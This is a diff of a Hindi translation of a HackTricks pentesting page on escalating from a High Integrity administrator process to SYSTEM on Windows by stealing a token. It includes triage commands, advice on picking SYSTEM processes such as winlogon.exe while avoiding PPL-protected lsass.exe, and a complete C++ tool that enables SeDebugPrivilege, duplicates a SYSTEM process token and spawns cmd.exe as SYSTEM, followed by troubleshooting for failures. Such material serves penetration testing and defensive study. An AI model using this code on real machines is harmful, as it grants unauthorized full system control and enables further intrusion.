@@ -1,10 +1,10 @@
-# High से System तक SeImpersonate
+# <span class="translation-source-anchor" id="seimpersonate-from-high-to-system"></span>SeImpersonate से High से System तक
 
 {{#include ../../banners/hacktricks-training.md}}
 
-यह पेज **High Integrity administrator process** से **`NT AUTHORITY\SYSTEM`** तक जाने के **manual** तरीके के बारे में है। इसमें **non-protected SYSTEM process** को **open** करना, उसके token को **duplicate** करना और उस token के साथ एक child process को **spawn** करना शामिल है।
+यह पेज **मैन्युअल** तरीके से **High Integrity एडमिनिस्ट्रेटर प्रोसेस** से **`NT AUTHORITY\SYSTEM`** तक जाने के बारे में है—**एक गैर-संरक्षित SYSTEM प्रोसेस खोलकर, उसका टोकन डुप्लिकेट करके और उस टोकन के साथ एक चाइल्ड प्रोसेस शुरू करके**।
 
-यदि आपके पास केवल **`SeImpersonatePrivilege`** / **`SeAssignPrimaryTokenPrivilege`** है, लेकिन आप किसी उपयुक्त SYSTEM process को **open** नहीं कर सकते, तो **Potato / named-pipe** path आमतौर पर अधिक विश्वसनीय होता है:
+अगर आपके पास केवल **`SeImpersonatePrivilege`** / **`SeAssignPrimaryTokenPrivilege`** है, लेकिन **किसी उपयुक्त SYSTEM प्रोसेस को खोल नहीं सकते**, तो **Potato / named-pipe** तरीका आम तौर पर ज़्यादा भरोसेमंद होता है:
 
 {{#ref}}
 named-pipe-client-impersonation.md
@@ -14,48 +14,51 @@ named-pipe-client-impersonation.md
 roguepotato-and-printspoofer.md
 {{#endref}}
 
-यदि आपका लक्ष्य केवल `SYSTEM` नहीं, बल्कि अधिकतम संभव privileges वाला **SYSTEM token** प्राप्त करना है, तो यह भी देखें:
+अगर आपका उद्देश्य केवल `SYSTEM` तक पहुँचना नहीं, बल्कि **जितने संभव हों उतने विशेषाधिकारों वाला SYSTEM टोकन** पाना है, तो यह भी देखें:
 
 {{#ref}}
 sedebug-+-seimpersonate-copy-token.md
 {{#endref}}
 
-## त्वरित triage
+## <span class="translation-source-anchor" id="quick-triage"></span>त्वरित जाँच
 
-Token चुराने का प्रयास करने से पहले, context को जल्दी से validate करें:
+टोकन चुराने की कोशिश करने से पहले, संदर्भ की तुरंत जाँच कर लें:
+
 ```cmd
 whoami /groups | findstr /i "high mandatory"
 whoami /priv | findstr /i "SeDebugPrivilege SeImpersonatePrivilege SeAssignPrimaryTokenPrivilege"
 ```
-व्यावहारिक नोट्स:
 
-- **High Integrity** admin token आमतौर पर **`SeDebugPrivilege` enable करने** और कई non-protected SYSTEM processes को खोलने के लिए पर्याप्त होता है।
-- **`CreateProcessWithTokenW` को caller पर `SeImpersonatePrivilege` की आवश्यकता होती है।** यदि यह API `1314` के साथ fail हो, तो SYSTEM primary token को duplicate करने के बाद `CreateProcessAsUserW` पर switch करें।
-- आधुनिक Windows पर **`lsass.exe` अक्सर खराब target होता है**, क्योंकि **LSA protection / PPL** administrators को भी `SeDebugPrivilege` के साथ access करने से रोकता है। इसके बजाय **`winlogon.exe`**, **`wininit.exe`**, **`services.exe`**, या SYSTEM के रूप में चलने वाले किसी शुरुआती **`svchost.exe`** को प्राथमिकता दें।
-- हर SYSTEM process का token समान रूप से उपयोगी नहीं होता। यदि आपको SYSTEM मिल जाए, लेकिन कुछ privileges missing दिखें, तो technique को broken मानने के बजाय किसी दूसरे SYSTEM process को आज़माएँ।
+व्यावहारिक सुझाव:
 
-## PID सावधानी से चुनें
+- **High Integrity** एडमिन टोकन आम तौर पर **`SeDebugPrivilege` सक्षम करने** और कई गैर-संरक्षित SYSTEM प्रोसेस खोलने के लिए पर्याप्त होता है।
+- कॉलर के पास **`CreateProcessWithTokenW` के लिए `SeImpersonatePrivilege` होना ज़रूरी है**। अगर यह API `1314` त्रुटि के साथ विफल हो, तो SYSTEM प्राइमरी टोकन डुप्लिकेट करने के बाद `CreateProcessAsUserW` का इस्तेमाल करें।
+- आधुनिक Windows पर, **`lsass.exe` अक्सर एक खराब लक्ष्य होता है** , क्योंकि **LSA protection / PPL** , `SeDebugPrivilege` वाले एडमिनिस्ट्रेटर के लिए भी पहुँच रोकता है। इसके बजाय SYSTEM के रूप में चल रहे **`winlogon.exe`**, **`wininit.exe`**, **`services.exe`**, या किसी शुरुआती **`svchost.exe`** को चुनें।
+- हर SYSTEM प्रोसेस का टोकन समान रूप से उपयोगी नहीं होता। अगर आपको SYSTEM मिल जाए, लेकिन कुछ विशेषाधिकार गायब दिखें, तो यह मानने के बजाय कि तकनीक काम नहीं कर रही, कोई दूसरा SYSTEM प्रोसेस आज़माएँ।
 
-इस technique को reliably काम कराने का सबसे आसान तरीका है कि ऐसा SYSTEM process **चुनें जिसकी DACL वास्तव में Administrators को process query करने और उसके token को duplicate करने की अनुमति देती हो।**
+## <span class="translation-source-anchor" id="pick-the-pid-carefully"></span>PID सावधानी से चुनें
 
-पहले इन अच्छे candidates को test करें:
+इसे भरोसेमंद तरीके से काम कराने का सबसे आसान तरीका है **ऐसा SYSTEM प्रोसेस चुनना जिसकी DACL वास्तव में Administrators को प्रोसेस की जानकारी देखने और उसका टोकन डुप्लिकेट करने की अनुमति देती हो**।
+
+पहले जाँचने के लिए अच्छे विकल्प:
 
 - `winlogon.exe`
 - `wininit.exe`
 - `services.exe`
-- SYSTEM के रूप में चलने वाले कुछ शुरुआती `svchost.exe` instances
+- SYSTEM के रूप में चल रहे कुछ शुरुआती `svchost.exe` इंस्टेंस
 
-Default रूप से इनसे बचें:
+आम तौर पर इनसे बचें:
 
-- उन hosts पर `lsass.exe` जहाँ **RunAsPPL / LSA protection** enabled हो
-- protected / security-sensitive processes, जो `SeDebugPrivilege` enable करने के बाद भी `Access denied` return करते हैं
+- उन होस्ट पर `lsass.exe` जहाँ **RunAsPPL / LSA protection** सक्षम है
+- संरक्षित / सुरक्षा-संवेदनशील प्रोसेस, जो `SeDebugPrivilege` सक्षम करने के बाद भी `Access denied` लौटाते हैं
 
-आप elevated रूप से चलाए गए **Process Explorer** या **Process Hacker** से candidate processes और उनके token/ACLs inspect कर सकते हैं।
+आप एलिवेटेड रूप से चल रहे **Process Explorer** या **Process Hacker** से संभावित प्रोसेस और उनके टोकन/ACL देख सकते हैं।
 
-### Code
+### <span class="translation-source-anchor" id="code"></span>कोड
 
-निम्नलिखित code [this access-token article](https://medium.com/@seemant.bisht24/understanding-and-abusing-access-tokens-part-ii-b9069f432962) से लिया गया है। यह **process ID को argument के रूप में स्वीकार करता है** और उस process के **user के रूप में** command shell शुरू करता है।<sup>[[3]](#references)</sup>\
-एक **High Integrity** process में चलाते समय आप **System के रूप में चल रहे process का PID indicate कर सकते हैं** (`winlogon`, `wininit` जैसे) और SYSTEM के रूप में `cmd.exe` execute कर सकते हैं।<sup>[[3]](#references)</sup>
+निम्नलिखित कोड [इस access-token लेख](https://medium.com/@seemant.bisht24/understanding-and-abusing-access-tokens-part-ii-b9069f432962) से लिया गया है। यह **एक आर्ग्युमेंट के रूप में प्रोसेस ID लेता है** और उस प्रोसेस के **उपयोगकर्ता के रूप में** कमांड शेल शुरू करता है।<sup>[[3]](#references)</sup>\
+High Integrity प्रोसेस में चलाकर आप **System के रूप में चल रहे प्रोसेस का PID दे सकते हैं** (जैसे `winlogon`, `wininit`) और SYSTEM के रूप में `cmd.exe` चला सकते हैं।<sup>[[3]](#references)</sup>
+
 ```cpp
 impersonateuser.exe 1234
 ```
@@ -67,143 +70,145 @@ impersonateuser.exe 1234
 #include <iostream>
 #include <Lmcons.h>
 BOOL SetPrivilege(
-HANDLE hToken,          // access token handle
-LPCTSTR lpszPrivilege,  // name of privilege to enable/disable
-BOOL bEnablePrivilege   // to enable or disable privilege
+	HANDLE hToken,          // access token handle
+	LPCTSTR lpszPrivilege,  // name of privilege to enable/disable
+	BOOL bEnablePrivilege   // to enable or disable privilege
 )
 {
-TOKEN_PRIVILEGES tp;
-LUID luid;
-if (!LookupPrivilegeValue(
-NULL,            // lookup privilege on local system
-lpszPrivilege,   // privilege to lookup
-&luid))        // receives LUID of privilege
-{
-printf("[-] LookupPrivilegeValue error: %u\n", GetLastError());
-return FALSE;
-}
-tp.PrivilegeCount = 1;
-tp.Privileges[0].Luid = luid;
-if (bEnablePrivilege)
-tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
-else
-tp.Privileges[0].Attributes = 0;
-// Enable the privilege or disable all privileges.
-if (!AdjustTokenPrivileges(
-hToken,
-FALSE,
-&tp,
-sizeof(TOKEN_PRIVILEGES),
-(PTOKEN_PRIVILEGES)NULL,
-(PDWORD)NULL))
-{
-printf("[-] AdjustTokenPrivileges error: %u\n", GetLastError());
-return FALSE;
-}
-if (GetLastError() == ERROR_NOT_ALL_ASSIGNED)
-{
-printf("[-] The token does not have the specified privilege. \n");
-return FALSE;
-}
-return TRUE;
+	TOKEN_PRIVILEGES tp;
+	LUID luid;
+	if (!LookupPrivilegeValue(
+		NULL,            // lookup privilege on local system
+		lpszPrivilege,   // privilege to lookup
+		&luid))        // receives LUID of privilege
+	{
+		printf("[-] LookupPrivilegeValue error: %u\n", GetLastError());
+		return FALSE;
+	}
+	tp.PrivilegeCount = 1;
+	tp.Privileges[0].Luid = luid;
+	if (bEnablePrivilege)
+		tp.Privileges[0].Attributes = SE_PRIVILEGE_ENABLED;
+	else
+		tp.Privileges[0].Attributes = 0;
+	// Enable the privilege or disable all privileges.
+	if (!AdjustTokenPrivileges(
+		hToken,
+		FALSE,
+		&tp,
+		sizeof(TOKEN_PRIVILEGES),
+		(PTOKEN_PRIVILEGES)NULL,
+		(PDWORD)NULL))
+	{
+		printf("[-] AdjustTokenPrivileges error: %u\n", GetLastError());
+		return FALSE;
+	}
+	if (GetLastError() == ERROR_NOT_ALL_ASSIGNED)
+	{
+		printf("[-] The token does not have the specified privilege. \n");
+		return FALSE;
+	}
+	return TRUE;
 }
 std::string get_username()
 {
-TCHAR username[UNLEN + 1];
-DWORD username_len = UNLEN + 1;
-GetUserName(username, &username_len);
-std::wstring username_w(username);
-std::string username_s(username_w.begin(), username_w.end());
-return username_s;
+	TCHAR username[UNLEN + 1];
+	DWORD username_len = UNLEN + 1;
+	GetUserName(username, &username_len);
+	std::wstring username_w(username);
+	std::string username_s(username_w.begin(), username_w.end());
+	return username_s;
 }
 int main(int argc, char** argv) {
-// Print whoami to compare to thread later
-printf("[+] Current user is: %s\n", (get_username()).c_str());
-// Grab PID from command line argument
-char* pid_c = argv[1];
-DWORD PID_TO_IMPERSONATE = atoi(pid_c);
-// Initialize variables and structures
-HANDLE tokenHandle = NULL;
-HANDLE duplicateTokenHandle = NULL;
-STARTUPINFO startupInfo;
-PROCESS_INFORMATION processInformation;
-ZeroMemory(&startupInfo, sizeof(STARTUPINFO));
-ZeroMemory(&processInformation, sizeof(PROCESS_INFORMATION));
-startupInfo.cb = sizeof(STARTUPINFO);
-// Add SE debug privilege
-HANDLE currentTokenHandle = NULL;
-BOOL getCurrentToken = OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES, &currentTokenHandle);
-if (SetPrivilege(currentTokenHandle, L"SeDebugPrivilege", TRUE))
-{
-printf("[+] SeDebugPrivilege enabled!\n");
-}
-// Call OpenProcess(), print return code and error code
-HANDLE processHandle = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, true, PID_TO_IMPERSONATE);
-if (GetLastError() == NULL)
-printf("[+] OpenProcess() success!\n");
-else
-{
-printf("[-] OpenProcess() Return Code: %i\n", processHandle);
-printf("[-] OpenProcess() Error: %i\n", GetLastError());
-}
-// Call OpenProcessToken(), print return code and error code
-BOOL getToken = OpenProcessToken(processHandle, MAXIMUM_ALLOWED, &tokenHandle);
-if (GetLastError() == NULL)
-printf("[+] OpenProcessToken() success!\n");
-else
-{
-printf("[-] OpenProcessToken() Return Code: %i\n", getToken);
-printf("[-] OpenProcessToken() Error: %i\n", GetLastError());
-}
-// Impersonate user in a thread
-BOOL impersonateUser = ImpersonateLoggedOnUser(tokenHandle);
-if (GetLastError() == NULL)
-{
-printf("[+] ImpersonatedLoggedOnUser() success!\n");
-printf("[+] Current user is: %s\n", (get_username()).c_str());
-printf("[+] Reverting thread to original user context\n");
-RevertToSelf();
-}
-else
-{
-printf("[-] ImpersonatedLoggedOnUser() Return Code: %i\n", getToken);
-printf("[-] ImpersonatedLoggedOnUser() Error: %i\n", GetLastError());
-}
-// Call DuplicateTokenEx(), print return code and error code
-BOOL duplicateToken = DuplicateTokenEx(tokenHandle, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenPrimary, &duplicateTokenHandle);
-if (GetLastError() == NULL)
-printf("[+] DuplicateTokenEx() success!\n");
-else
-{
-printf("[-] DuplicateTokenEx() Return Code: %i\n", duplicateToken);
-printf("[-] DupicateTokenEx() Error: %i\n", GetLastError());
-}
-// Call CreateProcessWithTokenW(), print return code and error code
-BOOL createProcess = CreateProcessWithTokenW(duplicateTokenHandle, LOGON_WITH_PROFILE, L"C:\\Windows\\System32\\cmd.exe", NULL, 0, NULL, NULL, &startupInfo, &processInformation);
-if (GetLastError() == NULL)
-printf("[+] Process spawned!\n");
-else
-{
-printf("[-] CreateProcessWithTokenW Return Code: %i\n", createProcess);
-printf("[-] CreateProcessWithTokenW Error: %i\n", GetLastError());
-}
-return 0;
+	// Print whoami to compare to thread later
+	printf("[+] Current user is: %s\n", (get_username()).c_str());
+	// Grab PID from command line argument
+	char* pid_c = argv[1];
+	DWORD PID_TO_IMPERSONATE = atoi(pid_c);
+	// Initialize variables and structures
+	HANDLE tokenHandle = NULL;
+	HANDLE duplicateTokenHandle = NULL;
+	STARTUPINFO startupInfo;
+	PROCESS_INFORMATION processInformation;
+	ZeroMemory(&startupInfo, sizeof(STARTUPINFO));
+	ZeroMemory(&processInformation, sizeof(PROCESS_INFORMATION));
+	startupInfo.cb = sizeof(STARTUPINFO);
+	// Add SE debug privilege
+	HANDLE currentTokenHandle = NULL;
+	BOOL getCurrentToken = OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES, &currentTokenHandle);
+	if (SetPrivilege(currentTokenHandle, L"SeDebugPrivilege", TRUE))
+	{
+		printf("[+] SeDebugPrivilege enabled!\n");
+	}
+	// Call OpenProcess(), print return code and error code
+	HANDLE processHandle = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, true, PID_TO_IMPERSONATE);
+	if (GetLastError() == NULL)
+		printf("[+] OpenProcess() success!\n");
+	else
+	{
+		printf("[-] OpenProcess() Return Code: %i\n", processHandle);
+		printf("[-] OpenProcess() Error: %i\n", GetLastError());
+	}
+	// Call OpenProcessToken(), print return code and error code
+	BOOL getToken = OpenProcessToken(processHandle, MAXIMUM_ALLOWED, &tokenHandle);
+	if (GetLastError() == NULL)
+		printf("[+] OpenProcessToken() success!\n");
+	else
+	{
+		printf("[-] OpenProcessToken() Return Code: %i\n", getToken);
+		printf("[-] OpenProcessToken() Error: %i\n", GetLastError());
+	}
+	// Impersonate user in a thread
+	BOOL impersonateUser = ImpersonateLoggedOnUser(tokenHandle);
+	if (GetLastError() == NULL)
+	{
+		printf("[+] ImpersonatedLoggedOnUser() success!\n");
+		printf("[+] Current user is: %s\n", (get_username()).c_str());
+		printf("[+] Reverting thread to original user context\n");
+		RevertToSelf();
+	}
+	else
+	{
+		printf("[-] ImpersonatedLoggedOnUser() Return Code: %i\n", getToken);
+		printf("[-] ImpersonatedLoggedOnUser() Error: %i\n", GetLastError());
+	}
+	// Call DuplicateTokenEx(), print return code and error code
+	BOOL duplicateToken = DuplicateTokenEx(tokenHandle, MAXIMUM_ALLOWED, NULL, SecurityImpersonation, TokenPrimary, &duplicateTokenHandle);
+	if (GetLastError() == NULL)
+		printf("[+] DuplicateTokenEx() success!\n");
+	else
+	{
+		printf("[-] DuplicateTokenEx() Return Code: %i\n", duplicateToken);
+		printf("[-] DupicateTokenEx() Error: %i\n", GetLastError());
+	}
+	// Call CreateProcessWithTokenW(), print return code and error code
+	BOOL createProcess = CreateProcessWithTokenW(duplicateTokenHandle, LOGON_WITH_PROFILE, L"C:\\Windows\\System32\\cmd.exe", NULL, 0, NULL, NULL, &startupInfo, &processInformation);
+	if (GetLastError() == NULL)
+		printf("[+] Process spawned!\n");
+	else
+	{
+		printf("[-] CreateProcessWithTokenW Return Code: %i\n", createProcess);
+		printf("[-] CreateProcessWithTokenW Error: %i\n", GetLastError());
+	}
+	return 0;
 }
 ```
-## उपयोगी API / access-right notes
 
-Sample `MAXIMUM_ALLOWED` का उपयोग करता है, लेकिन वास्तविक operations के लिए इसमें शामिल minimum components को याद रखना उपयोगी है:
+## <span class="translation-source-anchor" id="useful-api--access-right-notes"></span>उपयोगी API / पहुँच-अधिकार संबंधी नोट्स
 
-- `OpenProcessToken()` के लिए केवल यह आवश्यक है कि **process handle** को **`PROCESS_QUERY_LIMITED_INFORMATION`** के साथ खोला गया हो।
-- `CreateProcessWithTokenW()` का उपयोग करने के लिए **primary token handle** में **`TOKEN_QUERY | TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY`** होना आवश्यक है।<sup>[[1]](#references)</sup>
-- `DuplicateTokenEx()` को केवल impersonation token नहीं, बल्कि **primary token** (`TokenPrimary`) बनाना चाहिए।
-- यदि आपने पहले ही SYSTEM का impersonation कर लिया है और `CreateProcessWithTokenW()` फिर भी `1314` के साथ fail हो जाता है, तो इसके बजाय `CreateProcessAsUserW()` आज़माएँ।
+इस उदाहरण में `MAXIMUM_ALLOWED` का उपयोग किया गया है, लेकिन वास्तविक कार्रवाइयों के लिए यह याद रखना उपयोगी है कि न्यूनतम आवश्यक अनुमतियाँ कौन-सी हैं:
 
-इसका अर्थ है कि target process को `PROCESS_ALL_ACCESS` के साथ खोलना आमतौर पर अनावश्यक और अधिक noisy होता है; token को query करने के लिए आवश्यक rights का अनुरोध करना पर्याप्त है।
+- `OpenProcessToken()` के लिए केवल इतना आवश्यक है कि **प्रोसेस हैंडल** को **`PROCESS_QUERY_LIMITED_INFORMATION`** के साथ खोला गया हो।
+- `CreateProcessWithTokenW()` का उपयोग करने के लिए, **प्राइमरी टोकन हैंडल** में **`TOKEN_QUERY | TOKEN_DUPLICATE | TOKEN_ASSIGN_PRIMARY`** अनुमतियाँ होनी चाहिए।<sup>[[1]](#references)</sup>
+- `DuplicateTokenEx()` को **प्राइमरी टोकन** (`TokenPrimary`) बनाना चाहिए, केवल इम्पर्सोनेशन टोकन नहीं।
+- अगर आपने पहले ही SYSTEM के रूप में इम्पर्सोनेशन कर लिया है और `CreateProcessWithTokenW()` फिर भी `1314` त्रुटि के साथ विफल होता है, तो इसके बजाय `CreateProcessAsUserW()` आज़माएँ।
 
-## Error
+इसका मतलब है कि **लक्ष्य प्रोसेस को `PROCESS_ALL_ACCESS` के साथ खोलना आम तौर पर अनावश्यक है और टोकन की जाँच के लिए ज़रूरी अधिकार माँगने की तुलना में अधिक शोर पैदा करता है**।
 
-कुछ occasions पर आप System का impersonation करने का प्रयास कर सकते हैं, लेकिन यह काम नहीं करेगा और निम्नलिखित जैसा output दिखाएगा:
+## <span class="translation-source-anchor" id="error"></span>त्रुटि
+
+कभी-कभी आप System के रूप में इम्पर्सोनेशन करने की कोशिश कर सकते हैं, लेकिन यह काम नहीं करेगा और नीचे जैसा आउटपुट दिखेगा:
+
 ```cpp
 [+] OpenProcess() success!
 [+] OpenProcessToken() success!
@@ -214,45 +219,46 @@ Sample `MAXIMUM_ALLOWED` का उपयोग करता है, लेक�
 [-] CreateProcessWithTokenW Return Code: 0
 [-] CreateProcessWithTokenW Error: 1326
 ```
-इसका मतलब है कि भले ही आप High Integrity level पर चल रहे हों, **आपके पास उस target process/token पर पर्याप्त permissions नहीं हैं**।\
-आइए **Process Explorer** के साथ `svchost.exe` processes पर वर्तमान Administrator permissions की जाँच करें (आप **Process Hacker** का भी उपयोग कर सकते हैं):
 
-1. `svchost.exe` का एक process चुनें
-2. Right Click --> Properties
-3. "Security" Tab के अंदर नीचे दाईं ओर "Permissions" button पर क्लिक करें
+इसका मतलब है कि भले ही आप High Integrity स्तर पर चल रहे हों, **आपके पास उस लक्ष्य प्रोसेस/टोकन पर पर्याप्त अनुमतियाँ नहीं हैं**।\
+आइए **Process Explorer** (या **Process Hacker**) का उपयोग करके `svchost.exe` प्रोसेस पर मौजूदा Administrator अनुमतियाँ जाँचें:
+
+1. `svchost.exe` की कोई प्रोसेस चुनें
+2. राइट क्लिक --> Properties
+3. "Security" टैब में, नीचे दाईं ओर "Permissions" बटन पर क्लिक करें
 4. "Advanced" पर क्लिक करें
 5. "Administrators" चुनें और "Edit" पर क्लिक करें
 6. "Show advanced permissions" पर क्लिक करें
 
-![Code - Error: 6. "Show advanced permissions" पर क्लिक करें](<../../images/image (437).png>)
+![कोड - त्रुटि: 6. "Show advanced permissions" पर क्लिक करें](<../../images/image (437).png>)
 
-पिछली image में selected process पर "Administrators" के सभी privileges दिए गए हैं (जैसा कि आप देख सकते हैं, `svchost.exe` के मामले में उनके पास केवल "Query" privileges हैं)
+पिछली छवि में चुनी गई प्रोसेस पर "Administrators" के सभी अधिकार दिखाए गए हैं (जैसा कि `svchost.exe` के मामले में देखा जा सकता है, उनके पास केवल "Query" अधिकार हैं)
 
-`winlogon.exe` पर "Administrators" के privileges देखें:
+देखें कि `winlogon.exe` पर "Administrators" के पास कौन-से अधिकार हैं:
 
-![Code - Error: `winlogon.exe` पर "Administrators" के privileges देखें](<../../images/image (1102).png>)
+![कोड - त्रुटि: देखें कि winlogon.exe पर "Administrators" के पास कौन-से अधिकार हैं](<../../images/image (1102).png>)
 
-उस process के अंदर "Administrators" "Read Memory" और "Read Permissions" कर सकते हैं, जो संभवतः Administrators को इस process द्वारा उपयोग किए गए token को impersonate करने की अनुमति देता है।
+उस प्रोसेस के भीतर "Administrators" "Read Memory" और "Read Permissions" कर सकते हैं, जिससे संभवतः Administrators को इस प्रोसेस द्वारा उपयोग किए गए टोकन का इम्पर्सोनेशन करने की अनुमति मिलती है।
 
-### सामान्य failure causes
+### <span class="translation-source-anchor" id="common-failure-causes"></span>विफलता के सामान्य कारण
 
-- **`OpenProcess()` / `OpenProcessToken()` -> `5 (Access denied)`**: process DACL आपको block करता है, या target **protected/PPL** है। कोई अन्य SYSTEM process चुनें।
-- **`DuplicateTokenEx()` -> `5 (Access denied)`**: आपका token handle पर्याप्त rights के बिना खोला गया था, या target token DACL duplication को रोकता है।
-- **`CreateProcessWithTokenW()` -> `1314`**: caller के पास वर्तमान में **`SeImpersonatePrivilege`** enabled नहीं है। पहले इसे enable करने का प्रयास करें या duplicated primary token के साथ `CreateProcessAsUserW()` का उपयोग करें।
-- पिछली failures के बाद **`CreateProcessWithTokenW()` -> `1326`**: इसका अक्सर केवल यह अर्थ होता है कि पहले वाला token duplication/impersonation step fail हो गया, इसलिए child process launch करने के लिए कोई usable primary token नहीं है।
+- **`OpenProcess()` / `OpenProcessToken()` -> `5 (Access denied)`**: प्रोसेस का DACL आपको रोकता है, या लक्ष्य **संरक्षित/PPL** है। कोई दूसरी SYSTEM प्रोसेस चुनें।
+- **`DuplicateTokenEx()` -> `5 (Access denied)`**: आपका टोकन हैंडल पर्याप्त अधिकारों के बिना खोला गया था, या लक्ष्य टोकन का DACL डुप्लिकेशन रोकता है।
+- **`CreateProcessWithTokenW()` -> `1314`**: कॉलर के पास अभी **`SeImpersonatePrivilege`** सक्षम नहीं है। पहले इसे सक्षम करने का प्रयास करें या डुप्लिकेट किए गए प्राथमिक टोकन के साथ `CreateProcessAsUserW()` का उपयोग करें।
+- **`CreateProcessWithTokenW()` -> `1326`** पिछली विफलताओं के बाद: अक्सर इसका सीधा अर्थ है कि पहले वाला टोकन डुप्लिकेशन/प्रतिरूपण चरण विफल हो गया था, इसलिए चाइल्ड प्रोसेस लॉन्च करने के लिए कोई उपयोगी प्राथमिक टोकन उपलब्ध नहीं है।
 
-## Operator notes
+## <span class="translation-source-anchor" id="operator-notes"></span>ऑपरेटर के लिए नोट्स
 
-- यह technique तब बहुत उपयोगी है जब आप पहले से ही **local admin + high integrity** हों और किसी service या named-pipe coercion chain को शुरू किए बिना SYSTEM तक पहुँचने का quick, manual path चाहते हों।
-- Hardened Windows 11 / Server environments पर **LSA protection increasingly common है**, इसलिए ऐसा workflow जो यह मानता है कि `lsass.exe` हमेशा readable है, brittle होता है। **`winlogon.exe` / `wininit.exe` / `services.exe` आमतौर पर बेहतर first picks हैं**।<sup>[[2]](#references)</sup>
-- यदि आपको elevated admin desktop के बजाय **service account** context मिलता है, तो इस page की तुलना में **Potato family** आमतौर पर बेहतर fit होती है।
+- यह तकनीक तब बहुत काम आती है, जब आप पहले से ही **स्थानीय एडमिन + उच्च इंटेग्रिटी** में हों और कोई सर्विस या नामित-पाइप कोएर्शन चेन शुरू किए बिना SYSTEM तक पहुँचने का तेज़, मैन्युअल तरीका चाहते हों।
+- सुरक्षा-कठोर Windows 11 / Server परिवेशों में, **LSA सुरक्षा आम होती जा रही है**, इसलिए ऐसा वर्कफ़्लो जो मानकर चलता है कि `lsass.exe` हमेशा पढ़ा जा सकता है, भरोसेमंद नहीं है। **`winlogon.exe` / `wininit.exe` / `services.exe` आमतौर पर पहले चुनने के लिए बेहतर विकल्प हैं**.<sup>[[2]](#references)</sup>
+- अगर आपको उन्नत एडमिन डेस्कटॉप के बजाय **सर्विस अकाउंट** का संदर्भ मिलता है, तो इस पेज की तुलना में **Potato परिवार** आमतौर पर बेहतर विकल्प है।
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>संदर्भ
 
 - [1] [Microsoft: CreateProcessWithTokenW](https://learn.microsoft.com/en-us/windows/win32/api/winbase/nf-winbase-createprocesswithtokenw)
-- [2] [SensePost: Active Directory को LSASS को छुए बिना compromise करने के लिए Windows' tokens का दुरुपयोग](https://sensepost.com/blog/2022/abusing-windows-tokens-to-compromise-active-directory-without-touching-lsass/)
-- [3] [Process Tokens को समझना और उनका दुरुपयोग करना — Part II](https://medium.com/@seemant.bisht24/understanding-and-abusing-access-tokens-part-ii-b9069f432962)
+- [2] [SensePost: LSASS को छुए बिना Active Directory से समझौता करने के लिए Windows टोकन का दुरुपयोग](https://sensepost.com/blog/2022/abusing-windows-tokens-to-compromise-active-directory-without-touching-lsass/)
+- [3] [प्रोसेस टोकन को समझना और उनका दुरुपयोग — भाग II](https://medium.com/@seemant.bisht24/understanding-and-abusing-access-tokens-part-ii-b9069f432962)
 
 {{#include ../../banners/hacktricks-training.md}}
